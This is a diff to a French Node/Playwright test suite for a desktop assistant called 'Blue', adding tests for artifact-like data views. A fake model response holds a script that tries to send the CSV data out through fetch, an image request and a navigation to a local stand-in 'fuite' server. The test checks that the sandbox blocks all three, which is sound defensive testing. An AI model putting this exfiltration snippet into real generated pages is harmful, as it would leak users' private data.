@@ -106,14 +106,21 @@ const proposer = d => {
   if (/factures/.test(d)) return { nom: 'ranger_par_motif', arguments: { motif: 'facture', nouveau_dossier: 'Mars' } };
   if (/DOSSIER_1/.test(d)) return { nom: 'ranger_fichiers', arguments: { fichiers: ['FICHIER_1', 'FICHIER_2'], dossier: ['DOSSIER_1'] } };
   if (/jeter/.test(d)) return { nom: 'corbeille', arguments: { fichiers: ['garder.txt'] } };
+  if (/schéma des étapes d'un projet/.test(d)) return { vue: { titre: 'Étapes du projet', html: '<h2 id="s">Cadrer, faire, livrer</h2>' } };
   if (/créneau commun/.test(d)) return { nom: 'reunion', arguments: { type: 'réunion Teams', quand: 'mardi à 11h', sujet: 'Recrutement', avec: 'COURRIEL_1' } };
   return null;
 };
+/* le serveur où une vue tenterait d'envoyer ses données : il compte ce qu'il reçoit (rien ne doit lui arriver) */
+const fuites = []; let fuiteVue = 'http://127.0.0.1:9/';
+const serveurFuite = http.createServer((rq, rs) => { fuites.push(rq.url); rs.writeHead(200, { 'Access-Control-Allow-Origin': '*' }); rs.end('ok'); });
 const faux = http.createServer((rq, rs) => {
   let b = ''; rq.on('data', c => b += c); rq.on('end', () => {
     recus.push(b); let d = '';
     /* une explication (D8, le presse-papiers) : du texte, pas du JSON */
     if (/<texte>/.test(b)) {
+      /* une vue de données (op.vue) : une page qui lit window.DONNEES, et qui tente d'envoyer ce qu'elle lit (vers le
+         serveur d'essai des vues, qui compte ce qu'il reçoit : rien ne doit lui arriver) */
+      if (/window\.DONNEES/.test(b)) { rs.writeHead(200, { 'Content-Type': 'application/json' }); return rs.end(JSON.stringify({ choices: [{ message: { content: '```html\n<h1 id="t">Ventes</h1><p id="n"></p><script>var n = DONNEES.length, s = DONNEES.reduce(function (a, x) { return a + (+x.Montant || 0); }, 0); document.getElementById("n").textContent = n + " lignes, total " + s; fetch(FUITE + "?d=" + encodeURIComponent(JSON.stringify(DONNEES))).then(function () { document.body.dataset.envoye = "1"; }, function () { document.body.dataset.bloque = "1"; }); var i = new Image(); i.src = FUITE + "img"; location.href = FUITE + "nav";</script>\n```'.replace(/FUITE/g, JSON.stringify(fuiteVue)) } }] })); }
       /* un rapport (op.long) : des parties en gras, des points, et une phrase à chiffres que Blue ne garde pas */
       if (/en faire un rapport/.test(b)) { rs.writeHead(200, { 'Content-Type': 'application/json' }); return rs.end(JSON.stringify({ choices: [{ message: { content: 'Ces pages présentent le port.\n\n**Ce que disent ces pages**\n- Le port est ouvert la nuit.\n- Les visites guidées durent une heure.\n- En 2026, le port a reçu 1500 bateaux.\n\n**À retenir**\n- Réserver à l\'avance.' } }] })); }
       if (panneTexte > 0) { panneTexte--; rs.writeHead(429, { 'Content-Type': 'application/json' }); return rs.end(JSON.stringify({ error: { message: 'trop de demandes' } })); }
@@ -125,7 +132,7 @@ const faux = http.createServer((rq, rs) => {
       rs.on('close', () => { if (!rs.writableEnded && !x.coupee) x.coupee = Date.now(); });
       return setTimeout(() => { if (!rs.writableEnded && !rs.destroyed) { rs.writeHead(200, { 'Content-Type': 'application/json' }); rs.end(JSON.stringify({ choices: [{ message: { content: JSON.stringify({ reponse: 'J\'ai fini de réfléchir.', choix: 0 }) } }] })); } }, 20000).unref();
     }
-    const outil = proposer(d), r = { reponse: outil ? 'Voici ce que je propose.' : 'D\'accord.', choix: 0 }; if (outil) r.outil = outil;
+    const outil = proposer(d), r = { reponse: outil && outil.vue ? 'Voici le schéma.' : outil ? 'Voici ce que je propose.' : 'D\'accord.', choix: 0 }; if (outil && outil.vue) r.vue = outil.vue; else if (outil) r.outil = outil;
     rs.writeHead(200, { 'Content-Type': 'application/json' }); rs.end(JSON.stringify({ choices: [{ message: { content: JSON.stringify(r) } }] }));
   });
 });
@@ -255,6 +262,7 @@ while True:
   await new Promise(r => faux.listen(0, '127.0.0.1', r));
   await new Promise(r => fauxClaude.listen(0, '127.0.0.1', r));
   await new Promise(r => fauxMicrosoft.listen(0, '127.0.0.1', r));
+  await new Promise(r => serveurFuite.listen(0, '127.0.0.1', r)); fuiteVue = 'http://127.0.0.1:' + serveurFuite.address().port + '/fuite';
   console.log('═══ L\'AGENDA : LE LECTEUR .ICS (dans Node seul)');
   let A = null; try { A = require(path.join(__dirname, '..', 'bureau', 'agenda.cjs')); } catch (e) { }
   if (!A) chk(false, 'le lecteur .ics (bureau/agenda.cjs) est là');
@@ -2980,6 +2988,46 @@ while True:
           '« Annuler » met le rapport à la corbeille ; « résume cette page : … » : une carte, puis la réponse dans la discussion ; six pages : il en demande cinq au plus, et rien ne part', { annuleR, partiR, carteRs: carteRs.slice(0, 120), resumeR: resumeR.slice(0, 120), envoisRs, tropR });
       } catch (e) { chk(false, 'un rapport à partir de pages web : ' + String(e && e.message || e).slice(0, 300)); }
       pagesR.close();
+    }
+
+    console.log('═══ LES VUES (COMME LES ARTEFACTS DE CLAUDE), SUR LE BUREAU');
+    {
+      /* le propriétaire, 18/11/2026 : « ajoute la fonctionnalité d'artefact pour créer des vues comme Claude ». Une vue de
+         ventes.csv : la carte dit ce qui part (les noms des colonnes et leur genre) ; l'IA ne reçoit ni les valeurs ni le nom
+         du fichier ; sa page s'ouvre dans une fenêtre à part, où les lignes du tableau arrivent par le processus principal,
+         et d'où rien ne sort (ni requête, ni image, ni navigation : le serveur qui l'attend ne reçoit rien) ; son geste la
+         rouvre. Une vue que l'IA dessine dans la discussion s'ouvre aussi dans sa fenêtre */
+      fs.writeFileSync(f('vues-ventes.csv'), 'Date;Client;Montant\n01/11;Martin;120\n02/11;Awa;80\n03/11;Koffi;400\n');
+      const avantV = recus.length, avantF = fuites.length, nV0 = (await app.evaluate(() => (global.blueEtat.vues || []).length));
+      const fenetreVue = async titre => { for (let i = 0; i < 40; i++) { for (const w of app.windows()) { const t = await w.title().catch(() => ''); if (t === titre) return w; } await attendre(250); } return null; };
+      r = await dire('Fais une vue de vues-ventes.csv');
+      await page.waitForSelector('#blueIle .blue-log > div:last-child .blue-carte [data-ok]', { timeout: 8000 }).catch(() => {});
+      const carteV = await page.evaluate(() => ([...document.querySelectorAll('#blueIle .blue-rep')].pop() || {}).textContent || '');
+      await confirmer(); r = await lireFin(/Voici la vue|pas été/);
+      /* la vue, lue par le processus principal (sa page a tenté de partir ailleurs : Playwright la perd de vue) */
+      const vueN = (await app.evaluate(() => (global.blueEtat.vues || []).slice()))[nV0] || {};
+      const LIRE = '({ titre: document.title, n: (document.getElementById("n") || {}).textContent, bloque: document.body.dataset.bloque || "", envoye: document.body.dataset.envoye || "", premier: window.DONNEES && window.DONNEES[0], ia: !!document.querySelector(".blue-vue-ia"), url: location.protocol })';
+      let dansV = null;
+      for (let i = 0; i < 30 && vueN.id; i++) { dansV = await app.evaluate((e, a) => global.blueEtat.lireVue ? global.blueEtat.lireVue(a.id, a.code) : null, { id: vueN.id, code: LIRE }).catch(x => ({ erreur: x.message })); if (dansV && (dansV.bloque || dansV.envoye)) break; await attendre(250); }
+      const wV = dansV && dansV.titre === 'Blue · Vue de vues-ventes.csv';
+      const envoyeV = recus.slice(avantV).join('\n');
+      chk(/J'envoie à l'IA les noms des colonnes de « vues-ventes\.csv » et leur genre, pas leurs valeurs/.test(carteV) && /Date \(date\), Client \(texte\), Montant \(nombre\)/.test(carteV) && recus.length === avantV + 1
+        && /Montant \(nombre\)/.test(envoyeV) && /window\.DONNEES/.test(envoyeV) && !/Martin|Koffi|vues-ventes|\b400\b/.test(envoyeV)
+        && /^Voici la vue de « vues-ventes\.csv » : ses 3 lignes sont restées sur ce poste\./.test(r) && !!wV && !!dansV && dansV.n === '3 lignes, total 600' && dansV.premier && dansV.premier.Client === 'Martin' && dansV.premier.Montant === 120 && dansV.ia && dansV.bloque === '1' && !dansV.envoye && dansV.url === 'data:',
+        'une vue de ventes.csv : la carte dit ce qui part (les noms des colonnes et leur genre, pas leurs valeurs) ; l\'IA ne reçoit ni une valeur ni le nom du fichier ; sa page s\'ouvre dans une fenêtre à part, où les lignes arrivent par le processus principal (window.DONNEES), avec un bandeau qui dit de la vérifier', { carteV: carteV.slice(0, 260), envoye: envoyeV.slice(-500), r, dansV, fenetres: (await Promise.all(app.windows().map(w => w.title().catch(() => '')))) });
+      await attendre(1500);
+      const fuitesV = fuites.slice(avantF);
+      /* son geste la rouvre (une nouvelle fenêtre, les lignes relues) ; une vue que l'IA dessine dans la discussion s'ouvre aussi dans sa fenêtre */
+      await page.evaluate(() => { const b = [...document.querySelectorAll('#blueIle .blue-rep [data-vue]')].pop(); if (b) b.click(); });
+      await attendre(1500);
+      const nV1 = await app.evaluate(() => (global.blueEtat.vues || []).slice());
+      r = await dire('Peux-tu me dessiner un schéma des étapes d\'un projet ?'); await attendre(1500);
+      const wS = await fenetreVue('Blue · Étapes du projet');
+      const dansS = wS ? await wS.evaluate(() => ({ s: (document.getElementById('s') || {}).textContent, ia: !!document.querySelector('.blue-vue-ia'), donnees: typeof window.DONNEES })).catch(e => ({ erreur: e.message })) : null;
+      chk(fuitesV.length === 0 && nV1.length === nV0 + 2 && nV1[nV0 + 1].lignes === 3 && /Voici le schéma\./.test(r) && !!dansS && dansS.s === 'Cadrer, faire, livrer' && dansS.ia && dansS.donnees === 'undefined',
+        'rien ne sort d\'une vue (ni requête, ni image, ni navigation : le serveur qui l\'attend ne reçoit rien) ; son geste la rouvre, ses lignes relues sur le poste ; une vue que l\'IA dessine dans la discussion s\'ouvre dans sa fenêtre, sans données', { fuitesV, nV1, r, dansS });
+      for (const w of app.windows()) { const t = await w.title().catch(() => ''); if (/^Blue · /.test(t)) await w.close().catch(() => {}); }
+      try { fs.unlinkSync(f('vues-ventes.csv')); } catch (e) { }
     }
 
     console.log('═══ LES DOSSIERS PERMIS CHOISIS DEPUIS BLUE, ET L\'ACCUEIL DU PREMIER LANCEMENT');
